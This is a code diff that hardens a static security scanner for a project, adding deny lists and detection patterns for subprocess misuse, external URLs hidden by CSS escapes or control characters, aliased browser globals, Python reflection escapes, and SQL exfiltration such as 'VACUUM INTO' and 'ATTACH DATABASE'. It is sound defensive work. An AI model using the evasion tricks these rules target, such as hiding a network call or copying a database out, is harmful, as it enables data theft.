@@ -1018,6 +1018,44 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
                 f"{filename}:L{node.lineno}: unallowlisted Load reference to {node.id} (mutation/aliasing refused)"
             )
 
+    # Audit EVERY call/reference to `run_command_list` in evals/run_evals.py (closes B4.9 extra run_command_list!):
+    # Permitted ONLY as the 2 audited calls inside `main()`:
+    #   1. `run_command_list(GATES, 'gate')`
+    #   2. `run_command_list([row for row in GATE_CHECKS if row[0] not in GATE_CHECK_WAIVERS], 'gate-check')`
+    expected_rcl_calls = {
+        "run_command_list(GATES, 'gate')",
+        "run_command_list([row for row in GATE_CHECKS if row[0] not in GATE_CHECK_WAIVERS], 'gate-check')",
+    }
+    main_nodes = set(ast.walk(main_fn)) if main_fn is not None else set()
+    allowed_rcl_load_ids: set[int] = set()
+    seen_rcl_calls: list[str] = []
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Call) and isinstance(node.func, ast.Name) and node.func.id == "run_command_list":
+            csrc = ast.unparse(node)
+            if node in main_nodes and csrc in expected_rcl_calls:
+                allowed_rcl_load_ids.add(id(node.func))
+                seen_rcl_calls.append(csrc)
+            else:
+                findings.append(
+                    f"{filename}:L{node.lineno}: unallowlisted run_command_list() call {csrc!r}"
+                )
+    if set(seen_rcl_calls) != expected_rcl_calls or len(seen_rcl_calls) != 2:
+        findings.append(
+            f"{filename}: expected exact 2 audited run_command_list() calls in main(), got {seen_rcl_calls!r}"
+        )
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id == "run_command_list"
+            and id(node) not in allowed_rcl_load_ids
+        ):
+            findings.append(
+                f"{filename}:L{node.lineno}: unallowlisted reference/aliasing of run_command_list"
+            )
+    if _count_name_bindings(tree, "run_command_list") != 1:
+        findings.append(f"{filename}: run_command_list must never be rebound or shadowed")
+
     # Audit EVERY subprocess.* call in evals/run_evals.py:
     # ONLY `subprocess.run(shlex.split(cmd), capture_output=True, text=True, timeout=1800)` inside `run_command_list`
     rcl_fn = next(
@@ -1025,6 +1063,8 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
         None,
     )
     rcl_nodes = set(ast.walk(rcl_fn)) if rcl_fn is not None else set()
+    if rcl_fn is not None and _count_name_bindings(rcl_fn, "cmd") != 1:
+        findings.append(f"{filename}: run_command_list() must bind `cmd` strictly once in `for label, cmd in items:`")
     for node in ast.walk(tree):
         if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
             if isinstance(node.func.value, ast.Name) and node.func.value.id == "subprocess":
@@ -1037,13 +1077,21 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
                         f"{filename}:L{node.lineno}: forbidden subprocess.{node.func.attr}() in run_evals.py"
                     )
                 else:
-                    if not (node.args and ast.unparse(node.args[0]) == "shlex.split(cmd)"):
+                    if not (
+                        len(node.args) == 1
+                        and not isinstance(node.args[0], ast.Starred)
+                        and ast.unparse(node.args[0]) == "shlex.split(cmd)"
+                    ):
                         findings.append(
                             f"{filename}:L{node.lineno}: subprocess.run must execute shlex.split(cmd)"
                         )
                     for kw in node.keywords:
-                        if kw.arg == "shell" and _is_truthy_ast_value(kw.value):
-                            findings.append(f"{filename}:L{node.lineno}: shell=True forbidden in run_evals.py")
+                        if kw.arg is None:
+                            findings.append(f"{filename}:L{node.lineno}: **kwargs forbidden in run_evals.py subprocess.run")
+                        elif kw.arg not in ("capture_output", "text", "timeout"):
+                            findings.append(
+                                f"{filename}:L{node.lineno}: unallowlisted subprocess.run kwarg {kw.arg!r} in run_evals.py"
+                            )
     return findings
 
 
@@ -1140,10 +1188,17 @@ ALLOWED_WEB_INDEX_SCRIPTS: frozenset[str] = frozenset({
 })
 
 
+_C0_CONTROL_RE = re.compile(r"[\x00-\x1f]")
+_EDGE_C0_SPACE_RE = re.compile(r"^[\x00-\x20]+|[\x00-\x20]+$")
+
+
 def _is_external_or_whatwg_host_url(raw: str) -> bool:
-    """Detect absolute URLs, scheme-relative //host, and WHATWG backslash /\\host."""
+    """Detect absolute URLs, scheme-relative //host, WHATWG backslash /\\host, and C0 controls."""
+    # Any C0 control character (\x00..\x1f) in a URL string is rejected fail-closed!
+    if _C0_CONTROL_RE.search(raw):
+        return True
     # Strip ASCII tabs/CR/LF and leading/trailing C0 controls + spaces per WHATWG URL Standard.
-    cleaned = re.sub(r"[\t\r\n]", "", raw).strip(" \x00-\x1f")
+    cleaned = _EDGE_C0_SPACE_RE.sub("", re.sub(r"[\t\r\n]", "", raw))
     if not cleaned:
         return False
     # WHATWG special-scheme parser normalizes backslashes in authority-relative URLs.
@@ -1217,7 +1272,12 @@ class _IndexHTMLAuditor(html.parser.HTMLParser):
             self._style_buf = []
 
     def _check_url_attr(self, tag: str, attr: str, value: str) -> None:
-        cleaned = re.sub(r"[\t\r\n]", "", value).strip(" \x00-\x1f")
+        if _C0_CONTROL_RE.search(value):
+            self.findings.append(
+                f"{self.source}: forbidden C0 control char in <{tag} {attr}={value!r}>"
+            )
+            return
+        cleaned = _EDGE_C0_SPACE_RE.sub("", re.sub(r"[\t\r\n]", "", value))
         if not cleaned:
             return
         if tag == "a" and attr == "href" and self.strict_index:
@@ -1275,20 +1335,56 @@ def scan_index_html(text: str, source: str = "web/index.html", *, strict_index: 
 
 _CSS_URL_RE = re.compile(r"url\(\s*(?:'([^']*)'|\"([^\"]*)\"|([^)]*))\s*\)", re.I)
 _CSS_IMPORT_RE = re.compile(r"@import\s+(?:url\(\s*)?(?:'([^']*)'|\"([^\"]*)\"|([^\s;)]+))", re.I)
+_CSS_IMAGE_SET_RE = re.compile(r"(?:-webkit-)?image-set\(\s*([^)]*)\)", re.I)
+_CSS_QUOTED_STR_RE = re.compile(r"'([^']*)'|\"([^\"]*)\"")
+_CSS_HEX_ESCAPE_RE = re.compile(r"\\([0-9a-fA-F]{1,6})[ \t\r\n\f]?")
+
+
+def _decode_css_escapes(text: str) -> str:
+    """Decode CSS Syntax Level 3 backslash & hex escapes (e.g. \\75 rl / \\68 ttps)."""
+    # Line continuations (`\\\n`) dissolve in CSS strings
+    s = re.sub(r"\\\r?\n", "", text)
+
+    def _hex_sub(m: re.Match[str]) -> str:
+        cp = int(m.group(1), 16)
+        return chr(cp) if 0 < cp <= 0x10FFFF else "\ufffd"
+
+    s = _CSS_HEX_ESCAPE_RE.sub(_hex_sub, s)
+    # Single-char non-hex CSS escapes (`\:` -> `:`, `\u` -> `u`)
+    s = re.sub(r"\\([^\r\n\f0-9a-fA-F])", r"\1", s)
+    return s
 
 
 def scan_web_css(text: str, source: str = "web/src/tokens.css") -> list[str]:
     findings: list[str] = []
     # Strip CSS comments first so prose comments don't cause false positives.
     cleaned = re.sub(r"/\*.*?\*/", "", text, flags=re.S)
-    for m in _CSS_URL_RE.finditer(cleaned):
-        val = (m.group(1) or m.group(2) or m.group(3) or "").strip()
-        if _is_external_or_whatwg_host_url(val) or "\\" in val:
-            findings.append(f"{source}: external/WHATWG CSS url({val!r})")
-    for m in _CSS_IMPORT_RE.finditer(cleaned):
-        val = (m.group(1) or m.group(2) or m.group(3) or "").strip()
-        if _is_external_or_whatwg_host_url(val) or "\\" in val:
-            findings.append(f"{source}: external/WHATWG CSS @import {val!r}")
+    decoded = _decode_css_escapes(cleaned)
+    seen: set[str] = set()
+    for variant in (cleaned, decoded):
+        for m in _CSS_URL_RE.finditer(variant):
+            val = (m.group(1) or m.group(2) or m.group(3) or "").strip()
+            if _is_external_or_whatwg_host_url(val) or "\\" in val:
+                msg = f"{source}: external/WHATWG CSS url({val!r})"
+                if msg not in seen:
+                    seen.add(msg)
+                    findings.append(msg)
+        for m in _CSS_IMPORT_RE.finditer(variant):
+            val = (m.group(1) or m.group(2) or m.group(3) or "").strip()
+            if _is_external_or_whatwg_host_url(val) or "\\" in val:
+                msg = f"{source}: external/WHATWG CSS @import {val!r}"
+                if msg not in seen:
+                    seen.add(msg)
+                    findings.append(msg)
+        for m in _CSS_IMAGE_SET_RE.finditer(variant):
+            args_body = m.group(1)
+            for qm in _CSS_QUOTED_STR_RE.finditer(args_body):
+                val = (qm.group(1) if qm.group(1) is not None else qm.group(2) or "").strip()
+                if _is_external_or_whatwg_host_url(val) or "\\" in val:
+                    msg = f"{source}: external/WHATWG CSS image-set({val!r})"
+                    if msg not in seen:
+                        seen.add(msg)
+                        findings.append(msg)
     return findings
 
 
@@ -1371,10 +1467,11 @@ const GLOBAL_NET_HOSTS = new Set([
   'self',
   'navigator',
   'document',
+  'location',
 ]);
 const FORBIDDEN_CREATE_ELEMENT_TAGS = new Set([
   'script', 'iframe', 'link', 'img', 'audio', 'video',
-  'object', 'embed', 'form', 'source', 'track', 'style',
+  'object', 'embed', 'form', 'source', 'track', 'style', 'a',
 ]);
 const FORBIDDEN_KEYS = new Set([
   'allow_training',
@@ -1405,13 +1502,31 @@ const AUDITED_FETCH_PARAM_FILES = new Set([
 ]);
 
 function isExternalOrWhatwgUrl(raw) {
-  const cleaned = String(raw).replace(/[\t\r\n]/g, '').trim();
+  const cleaned = String(raw).replace(/[\x00-\x1f]/g, '').trim();
   if (!cleaned) return false;
   const norm = cleaned.replace(/\\/g, '/');
   if (norm.startsWith('//')) return true;
   if (/(?:https?|wss?|ftp|file):/i.test(norm)) return true;
   if (/^javascript:/i.test(norm)) return true;
   return false;
+}
+
+function unwrapTsExpr(expr) {
+  let cur = expr;
+  while (cur) {
+    if (
+      ts.isParenthesizedExpression(cur) ||
+      ts.isAsExpression(cur) ||
+      ts.isNonNullExpression(cur) ||
+      ts.isTypeAssertionExpression(cur) ||
+      (typeof ts.isSatisfiesExpression === 'function' && ts.isSatisfiesExpression(cur))
+    ) {
+      cur = cur.expression;
+    } else {
+      break;
+    }
+  }
+  return cur;
 }
 
 function isRelativeTestOrFixtureImport(spec) {
@@ -1447,34 +1562,57 @@ function scanBatch(files) {
 
     const constInits = new Map();
     const constCounts = new Map();
+    const consoleReadAliases = new Set(['read', 'consoleRead']);
+    function isUseConsoleReadCall(expr) {
+      const u = unwrapTsExpr(expr);
+      return (
+        u &&
+        ts.isCallExpression(u) &&
+        ts.isIdentifier(u.expression) &&
+        u.expression.text === 'useConsoleRead'
+      );
+    }
     function collectConsts(node) {
       if (ts.isVariableStatement(node)) {
         const isConst = (node.declarationList.flags & ts.NodeFlags.Const) !== 0;
-        if (isConst) {
-          for (const decl of node.declarationList.declarations) {
-            if (ts.isIdentifier(decl.name) && decl.initializer) {
-              const nm = decl.name.text;
+        for (const decl of node.declarationList.declarations) {
+          if (ts.isIdentifier(decl.name) && decl.initializer) {
+            const nm = decl.name.text;
+            if (isUseConsoleReadCall(decl.initializer)) {
+              consoleReadAliases.add(nm);
+            }
+            if (isConst) {
               constCounts.set(nm, (constCounts.get(nm) || 0) + 1);
               constInits.set(nm, decl.initializer);
             }
           }
         }
       }
+      if (
+        ts.isBinaryExpression(node) &&
+        node.operatorToken.kind === ts.SyntaxKind.EqualsToken &&
+        ts.isIdentifier(node.left) &&
+        isUseConsoleReadCall(node.right)
+      ) {
+        consoleReadAliases.add(node.left.text);
+      }
       ts.forEachChild(node, collectConsts);
     }
     collectConsts(sf);
 
-    function resolveStaticStr(node) {
-      if (ts.isStringLiteral(node) || ts.isNoSubstitutionTemplateLiteral(node)) {
-        return node.text;
+    function resolveStaticStr(node, depth = 0) {
+      if (!node || depth > 8) return null;
+      const u = unwrapTsExpr(node);
+      if (ts.isStringLiteral(u) || ts.isNoSubstitutionTemplateLiteral(u)) {
+        return u.text;
       }
-      if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
-        const l = resolveStaticStr(node.left);
-        const r = resolveStaticStr(node.right);
+      if (ts.isBinaryExpression(u) && u.operatorToken.kind === ts.SyntaxKind.PlusToken) {
+        const l = resolveStaticStr(u.left, depth + 1);
+        const r = resolveStaticStr(u.right, depth + 1);
         if (l !== null && r !== null) return l + r;
       }
-      if (ts.isParenthesizedExpression(node)) {
-        return resolveStaticStr(node.expression);
+      if (ts.isIdentifier(u) && constCounts.get(u.text) === 1 && constInits.has(u.text)) {
+        return resolveStaticStr(constInits.get(u.text), depth + 1);
       }
       return null;
     }
@@ -1675,9 +1813,12 @@ function scanBatch(files) {
       }
       if (ts.isElementAccessExpression(node) && node.argumentExpression) {
         const key = resolveStaticStr(node.argumentExpression);
-        const isGlobalHost = ts.isIdentifier(node.expression) && GLOBAL_NET_HOSTS.has(node.expression.text);
+        const targetExpr = unwrapTsExpr(node.expression);
+        const isGlobalHost =
+          (ts.isIdentifier(targetExpr) && GLOBAL_NET_HOSTS.has(targetExpr.text)) ||
+          (ts.isPropertyAccessExpression(targetExpr) && GLOBAL_NET_HOSTS.has(targetExpr.name.text));
         if (isGlobalHost) {
-          report(node, `forbidden dynamic/computed access on ${node.expression.text}[...]`);
+          report(node, `forbidden dynamic/computed access on global host [...]`);
         } else if (key && (FORBIDDEN_NET_IDS.has(key) || FORBIDDEN_PROP_NAMES.has(key) || key === 'fetch')) {
           report(node, `forbidden computed browser network access [${JSON.stringify(key)}]`);
         }
@@ -1740,6 +1881,10 @@ function scanBatch(files) {
             report(node, `forbidden JSX egress/media tag <${tag}>`);
           }
           for (const attr of node.attributes.properties) {
+            if (ts.isJsxSpreadAttribute(attr)) {
+              report(attr, `forbidden JSX spread attribute on <${tag}>`);
+              continue;
+            }
             if (!ts.isJsxAttribute(attr) || !ts.isIdentifier(attr.name)) continue;
             const aname = attr.name.text;
             if (aname === 'dangerouslySetInnerHTML') {
@@ -1807,10 +1952,43 @@ function scanBatch(files) {
         if (node.expression.kind === ts.SyntaxKind.ImportKeyword) {
           report(node, 'forbidden dynamic import() in shipped web code');
         }
+        // Direct call on `useConsoleRead()(url)` without naming
+        if (isUseConsoleReadCall(node.expression)) {
+          if (node.arguments.length === 0 || !isApiPathExpr(node.arguments[0])) {
+            report(node, 'useConsoleRead()(...) target must be a static /api/ path expression');
+          }
+        }
         if (ts.isIdentifier(node.expression)) {
           const fn = node.expression.text;
           if (fn === 'require' || fn === 'eval' || fn === 'Function' || fn === 'open') {
             report(node, `forbidden dynamic/navigation call ${fn}()`);
+          }
+          if (fn === 'createElement') {
+            if (node.arguments.length === 0) {
+              report(node, 'createElement() with no tag');
+            } else {
+              const arg0 = unwrapTsExpr(node.arguments[0]);
+              const tag = resolveStaticStr(arg0);
+              if (tag !== null) {
+                if (FORBIDDEN_CREATE_ELEMENT_TAGS.has(tag.toLowerCase())) {
+                  report(node, `forbidden createElement(${JSON.stringify(tag)})`);
+                }
+              } else {
+                // Allow React Context.Provider / PascalCase component identifiers only
+                const isProviderProp =
+                  ts.isPropertyAccessExpression(arg0) &&
+                  ts.isIdentifier(arg0.expression) &&
+                  /^[A-Z]/.test(arg0.expression.text) &&
+                  arg0.name.text === 'Provider';
+                const isPascalComp =
+                  ts.isIdentifier(arg0) &&
+                  /^[A-Z]/.test(arg0.text) &&
+                  !(constCounts.get(arg0.text) === 1 && constInits.has(arg0.text) && resolveStaticStr(constInits.get(arg0.text)) !== null);
+                if (!isProviderProp && !isPascalComp) {
+                  report(node, 'forbidden dynamic createElement() tag');
+                }
+              }
+            }
           }
           if (fn === 'fetch') {
             if (node.arguments.length === 0) {
@@ -1822,7 +2000,7 @@ function scanBatch(files) {
               }
             }
           }
-          if ((fn === 'read' || fn === 'consoleRead') && node.arguments.length > 0) {
+          if (consoleReadAliases.has(fn) && node.arguments.length > 0) {
             if (!isApiPathExpr(node.arguments[0])) {
               report(node, `${fn}() target must be a static /api/ path expression`);
             }
@@ -1866,14 +2044,33 @@ function scanBatch(files) {
           if (
             prop === 'createElement' &&
             ts.isIdentifier(node.expression.expression) &&
-            node.expression.expression.text === 'document'
+            (node.expression.expression.text === 'document' || node.expression.expression.text === 'React')
           ) {
             if (node.arguments.length === 0) {
-              report(node, 'document.createElement() with no tag');
+              report(node, `${node.expression.expression.text}.createElement() with no tag`);
             } else {
-              const tag = resolveStaticStr(node.arguments[0]);
-              if (tag === null || FORBIDDEN_CREATE_ELEMENT_TAGS.has(tag.toLowerCase())) {
-                report(node, `forbidden document.createElement(${JSON.stringify(tag)})`);
+              const arg0 = unwrapTsExpr(node.arguments[0]);
+              const tag = resolveStaticStr(arg0);
+              if (node.expression.expression.text === 'document') {
+                if (tag === null || FORBIDDEN_CREATE_ELEMENT_TAGS.has(tag.toLowerCase())) {
+                  report(node, `forbidden document.createElement(${JSON.stringify(tag)})`);
+                }
+              } else {
+                if (tag !== null) {
+                  if (FORBIDDEN_CREATE_ELEMENT_TAGS.has(tag.toLowerCase())) {
+                    report(node, `forbidden React.createElement(${JSON.stringify(tag)})`);
+                  }
+                } else {
+                  const isProviderProp =
+                    ts.isPropertyAccessExpression(arg0) &&
+                    ts.isIdentifier(arg0.expression) &&
+                    /^[A-Z]/.test(arg0.expression.text) &&
+                    arg0.name.text === 'Provider';
+                  const isPascalComp = ts.isIdentifier(arg0) && /^[A-Z]/.test(arg0.text);
+                  if (!isProviderProp && !isPascalComp) {
+                    report(node, 'forbidden dynamic React.createElement() tag');
+                  }
+                }
               }
             }
           }
@@ -1939,6 +2136,45 @@ function scanBatch(files) {
           if (!isDirectCall && !isPropName) {
             report(node, 'forbidden non-call reference/aliasing of open');
           }
+        }
+        // Forbid aliasing or destructuring global hosts (`window`, `globalThis`, `self`, `navigator`, `document`, `location`)
+        if (GLOBAL_NET_HOSTS.has(node.text)) {
+          const p = node.parent;
+          const isPropAccessBase = p && ts.isPropertyAccessExpression(p) && p.expression === node;
+          const isPropName = p && (
+            ts.isPropertyAssignment(p) ||
+            ts.isPropertyAccessExpression(p) ||
+            ts.isPropertySignature(p) ||
+            ts.isJsxAttribute(p) ||
+            ts.isBindingElement(p) ||
+            ts.isTypeReferenceNode(p) ||
+            ts.isParameter(p) ||
+            ts.isVariableDeclaration(p) && p.name === node
+          ) && (p.name === node || p.typeName === node);
+          // Exact single audited fallback in ReportPage.tsx: `const doc = target?.ownerDocument ?? document`
+          const isAuditedOwnerDocFallback =
+            rel === 'web/src/ReportPage.tsx' &&
+            node.text === 'document' &&
+            p &&
+            ts.isBinaryExpression(p) &&
+            p.operatorToken.kind === ts.SyntaxKind.QuestionQuestionToken &&
+            p.right === node &&
+            ts.isPropertyAccessExpression(p.left) &&
+            p.left.name.text === 'ownerDocument';
+          if (!isPropAccessBase && !isPropName && !isAuditedOwnerDocFallback) {
+            report(node, `forbidden aliasing/destructuring/non-member reference to global ${node.text}`);
+          }
+        }
+      }
+      // Forbid destructuring or aliasing `window.location` / `window.navigator` / etc.
+      if (
+        ts.isPropertyAccessExpression(node) &&
+        GLOBAL_NET_HOSTS.has(node.name.text)
+      ) {
+        const p = node.parent;
+        const isPropChain = p && ts.isPropertyAccessExpression(p) && p.expression === node;
+        if (!isPropChain) {
+          report(node, `forbidden aliasing/destructuring/computed access of .${node.name.text}`);
         }
       }
       if (ts.isPropertyAssignment(node)) {
@@ -2206,6 +2442,65 @@ ALLOWED_EVAL_CLIENT_MODULE_IMPORTERS: frozenset[str] = frozenset({
     "evals/tranche/adversarial_eval.py",
     "evals/tranche/grade_private_twin.py",
 })
+# Closed positive importer allowlist for `packages.spine.understand.router` (P0-1):
+ALLOWED_UNDERSTAND_ROUTER_IMPORTERS: dict[str, frozenset[str]] = {
+    "packages/spine/api/console_api.py": frozenset({"PROVIDERS"}),
+    "packages/spine/understand/health_store.py": frozenset({"NoRatifiedRoute", "route_in_force"}),
+    "packages/spine/worker.py": frozenset({
+        "NoRatifiedRoute", "PROVIDERS", "UnpricedPair",
+        "build_call", "price_in_force", "route_in_force",
+    }),
+    "evals/tranche/probe_dag.py": frozenset({"build_call"}),
+    "evals/tranche/run_tranche.py": frozenset({"route_in_force"}),
+}
+ALLOWED_EVAL_ROUTER_MODULE_IMPORTERS: frozenset[str] = frozenset({
+    "evals/tranche/adversarial_eval.py",
+})
+# Transitive re-export ban (P0-1): privileged/egress symbols may NEVER be imported
+# from any non-owning module (closes `from session import oidc`, `from verify import subprocess`, etc.)!
+FORBIDDEN_REEXPORT_SYMBOLS: frozenset[str] = frozenset({
+    "subprocess", "socket", "os", "posix", "sys", "oidc", "urllib", "http",
+    "make_openai_compat_call", "make_anthropic_call", "build_call", "stream_call",
+    "_fetch", "_OPENER", "anyio", "sqlite3", "ctypes", "importlib",
+    "wire_transport", "tsa", "write_export", "logging",
+})
+ALLOWED_OWNING_REEXPORT_SOURCES: frozenset[tuple[str, str]] = frozenset({
+    ("packages.spine.api", "oidc"),
+    ("packages.spine.understand.client", "stream_call"),
+    ("packages.spine.understand.provider", "make_anthropic_call"),
+    ("packages.spine.understand.provider", "make_openai_compat_call"),
+    ("packages.spine.understand.router", "build_call"),
+    ("packages.spine.notify", "wire_transport"),
+    ("packages.spine.proof", "tsa"),
+    ("packages.spine.proof.export", "write_export"),
+})
+# Narrow stdlib & runtime dep allowlists (P0-2):
+ALLOWED_INSPECT_IMPORTERS: frozenset[str] = frozenset({
+    "packages/spine/worker.py",
+})
+ALLOWED_INSPECT_ATTRS: frozenset[str] = frozenset({
+    "signature", "Parameter",
+})
+ALLOWED_SQLITE3_IMPORTERS: frozenset[str] = frozenset({
+    "packages/spine/operations/beat_watch.py",
+    "packages/spine/triage/handoff_fake.py",
+})
+ALLOWED_STARLETTE_IMPORTS: dict[str, frozenset[tuple[str, str]]] = {
+    "packages/spine/api/app.py": frozenset({
+        ("starlette.concurrency", "run_in_threadpool"),
+        ("starlette.exceptions", "HTTPException"),
+    }),
+    "packages/spine/api/ask_door.py": frozenset({
+        ("starlette.concurrency", "run_in_threadpool"),
+    }),
+    "packages/spine/api/body_limit.py": frozenset({
+        ("starlette.exceptions", "HTTPException"),
+    }),
+}
+ALLOWED_LOGGING_ATTRS: frozenset[str] = frozenset({
+    "getLogger", "basicConfig", "INFO", "WARNING", "ERROR", "DEBUG", "CRITICAL",
+    "Logger", "NullHandler",
+})
 # Exact single audited eval import of a helper from packages.spine.tests:
 ALLOWED_EVAL_TEST_IMPORTS: frozenset[tuple[str, str, str]] = frozenset({
     ("evals/tranche/grade_private_twin.py", "packages.spine.tests", "corpus_harness"),
@@ -2234,6 +2529,7 @@ ALLOWED_DYNAMIC_GETATTR_SITES: frozenset[tuple[str, str, str]] = frozenset({
     ("packages/spine/operations/beat_watch.py", "__post_init__", "self"),
     ("packages/spine/workorder/contract.py", "__post_init__", "self"),
     ("packages/spine/workorder/store.py", "record_poll", "result"),
+    ("packages/spine/tests/corpus_harness.py", "disagreements", "claim"),
 })
 # Exact single audited dunder `getattr` in the codebase:
 ALLOWED_DUNDER_GETATTR_SITES: frozenset[tuple[str, str]] = frozenset({
@@ -2243,8 +2539,9 @@ FORBIDDEN_REFLECTION_DUNDERS: frozenset[str] = frozenset({
     "__builtins__", "__globals__", "__subclasses__", "__import__",
     "__bases__", "__loader__", "__spec__", "__code__", "__closure__",
     "__func__", "__getattribute__", "__delattr__",
-    "f_builtins", "f_globals", "f_locals",
-    "_getframe", "currentframe", "stack", "getmembers", "getattr_static",
+    "__traceback__", "__get__",
+    "f_builtins", "f_globals", "f_locals", "tb_frame",
+    "_getframe", "currentframe", "stack", "getmembers", "getmembers_static", "getattr_static",
     "meta_path", "path_hooks", "path_importer_cache", "find_spec", "load_module",
 })
 ALLOWED_EXEC_MODULE_SITES: frozenset[tuple[str, str]] = frozenset({
@@ -2252,7 +2549,8 @@ ALLOWED_EXEC_MODULE_SITES: frozenset[tuple[str, str]] = frozenset({
     ("evals/tranche/run_tranche.py", "_HARNESS_SPEC.loader.exec_module"),
 })
 FORBIDDEN_REFLECTION_NAMES: frozenset[str] = frozenset({
-    "_getframe", "currentframe", "getmembers", "getattr_static",
+    "_getframe", "currentframe", "getmembers", "getmembers_static", "getattr_static",
+    "tb_frame",
     "meta_path", "path_hooks", "path_importer_cache", "find_spec", "load_module", "exec_module",
 })
 ALLOWED_DICT_DUNDER_SITES: frozenset[tuple[str, str]] = frozenset({
@@ -2284,11 +2582,12 @@ GATED_PARENT_PACKAGES: frozenset[str] = frozenset({
     "http",
 })
 GATED_SUBMODULE_ATTRS: frozenset[str] = frozenset({
-    "provider", "client", "wire_transport", "oidc", "tsa", "export", "request",
+    "provider", "client", "router", "wire_transport", "oidc", "tsa", "export", "request",
 })
 PERSISTENCE_NON_CALL_ATTRS: frozenset[str] = frozenset({
-    "open", "write_text", "write_bytes", "write_export", "write", "fdopen",
-    "rename", "replace", "link", "symlink", "mknod",
+    "open", "write_text", "write_bytes", "write_export", "write", "pwrite", "writev", "pwritev",
+    "sendfile", "copy_file_range", "fdopen",
+    "rename", "replace", "link", "symlink", "hardlink_to", "symlink_to", "mknod",
     "copy", "copy2", "copyfile", "copytree", "move", "make_archive", "copyfileobj",
     "connect", "Connection", "FileHandler", "RotatingFileHandler",
     "TimedRotatingFileHandler", "WatchedFileHandler", "NamedTemporaryFile", "mkstemp",
@@ -2372,7 +2671,11 @@ _PERSON_TABLE_RE = re.compile(
     re.I,
 )
 _SQL_COPY_TO_RE = re.compile(
-    r"\bCOPY\b[\s\S]{0,200}\bTO\b",
+    r"\bCOPY\b[\s\S]*?\bTO\b",
+    re.I,
+)
+_SQL_SQLITE_EXFIL_RE = re.compile(
+    r"\bVACUUM\b[\s\S]*?\bINTO\b|\bATTACH\s+(?:DATABASE\s+)?",
     re.I,
 )
 
@@ -2446,6 +2749,7 @@ def _resolve_str_values(
     env: dict[str, set[str]],
     *,
     depth: int = 0,
+    seq_env: dict[str, list[set[str]]] | None = None,
 ) -> tuple[set[str], bool]:
     """Unified string expression resolver.
 
@@ -2551,19 +2855,37 @@ def _resolve_str_values(
                         return out_mod, False
         return set(), True
 
-    if isinstance(node, ast.Subscript) and isinstance(node.slice, ast.Slice):
-        bvals, bdyn = _resolve_str_values(node.value, env, depth=depth + 1)
-        lo = _resolve_int(node.slice.lower) if node.slice.lower is not None else None
-        hi = _resolve_int(node.slice.upper) if node.slice.upper is not None else None
-        st = _resolve_int(node.slice.step) if node.slice.step is not None else None
-        if (
-            (node.slice.lower is None or lo is not None)
-            and (node.slice.upper is None or hi is not None)
-            and (node.slice.step is None or st is not None)
-            and st != 0
-            and bvals
-        ):
-            return {v[slice(lo, hi, st)] for v in bvals}, bdyn
+    if isinstance(node, ast.Subscript):
+        if isinstance(node.slice, ast.Slice):
+            bvals, bdyn = _resolve_str_values(node.value, env, depth=depth + 1, seq_env=seq_env)
+            lo = _resolve_int(node.slice.lower) if node.slice.lower is not None else None
+            hi = _resolve_int(node.slice.upper) if node.slice.upper is not None else None
+            st = _resolve_int(node.slice.step) if node.slice.step is not None else None
+            if (
+                (node.slice.lower is None or lo is not None)
+                and (node.slice.upper is None or hi is not None)
+                and (node.slice.step is None or st is not None)
+                and st != 0
+                and bvals
+            ):
+                return {v[slice(lo, hi, st)] for v in bvals}, bdyn
+            return set(), True
+        # Constant integer indexing on list/tuple literals, tracked sequences, or strings (P1-1 B5.3):
+        idx = _resolve_int(node.slice)
+        if idx is not None:
+            if isinstance(node.value, (ast.List, ast.Tuple)):
+                elts = node.value.elts
+                if -len(elts) <= idx < len(elts):
+                    return _resolve_str_values(elts[idx], env, depth=depth + 1, seq_env=seq_env)
+            elif isinstance(node.value, ast.Name) and seq_env and node.value.id in seq_env:
+                seq = seq_env[node.value.id]
+                if -len(seq) <= idx < len(seq) and seq[idx]:
+                    return set(seq[idx]), False
+            else:
+                bvals, bdyn = _resolve_str_values(node.value, env, depth=depth + 1, seq_env=seq_env)
+                out_idx = {v[idx] for v in bvals if -len(v) <= idx < len(v)}
+                if out_idx:
+                    return out_idx, bdyn
         return set(), True
 
     if isinstance(node, ast.Call):
@@ -2792,7 +3114,7 @@ def _build_scope_envs(
     def _record_binding(name: str, value: ast.AST | None) -> None:
         if value is None:
             return
-        vals, _ = _resolve_str_values(value, str_env)
+        vals, _ = _resolve_str_values(value, str_env, seq_env=seq_env)
         if vals:
             str_env.setdefault(name, set()).update(vals)
         seq = _resolve_seq_of_strings(value, str_env, seq_env)
@@ -2801,6 +3123,16 @@ def _build_scope_envs(
         al = _alias_of(value)
         if al:
             alias_env[name] = al
+
+    def _bind_target(tgt: ast.AST, val: ast.AST | None) -> None:
+        if val is None:
+            return
+        if isinstance(tgt, ast.Name):
+            _record_binding(tgt.id, val)
+        elif isinstance(tgt, (ast.Tuple, ast.List)) and isinstance(val, (ast.Tuple, ast.List)):
+            if len(tgt.elts) == len(val.elts):
+                for te, ve in zip(tgt.elts, val.elts):
+                    _bind_target(te, ve)
 
     def _iter_scope_nodes(nodes: list[ast.stmt]):
         """Yield AST nodes belonging to this scope without descending into nested function bodies."""
@@ -2812,7 +3144,7 @@ def _build_scope_envs(
                 continue
             stack_n.extend(ast.iter_child_nodes(cur))
 
-    # Seed from imports and assignments (2 passes so simple forward/chained defs settle).
+    # Seed from imports, assignments, tuple unpacks, and for-loops (2 passes so chained defs settle).
     scope_nodes = list(_iter_scope_nodes(body))
     for _pass in range(2):
         for node in scope_nodes:
@@ -2829,12 +3161,22 @@ def _build_scope_envs(
                     alias_env[local] = f"{mod}.{a.name}" if mod else a.name
             elif isinstance(node, ast.Assign):
                 for tgt in node.targets:
-                    if isinstance(tgt, ast.Name):
-                        _record_binding(tgt.id, node.value)
+                    _bind_target(tgt, node.value)
             elif isinstance(node, ast.AnnAssign) and isinstance(node.target, ast.Name):
                 _record_binding(node.target.id, node.value)
             elif isinstance(node, ast.NamedExpr) and isinstance(node.target, ast.Name):
                 _record_binding(node.target.id, node.value)
+            elif isinstance(node, ast.For):
+                if isinstance(node.target, ast.Name):
+                    seq = _resolve_seq_of_strings(node.iter, str_env, seq_env)
+                    if seq:
